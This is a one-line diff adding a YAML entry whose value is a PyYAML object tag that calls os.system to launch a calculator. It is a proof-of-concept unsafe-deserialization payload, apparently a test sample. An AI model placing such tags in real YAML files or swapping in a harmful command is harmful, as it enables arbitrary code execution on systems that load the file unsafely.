@@ -1,0 +1,1 @@
+bars: !!python/object/apply:os.system ["calc"]
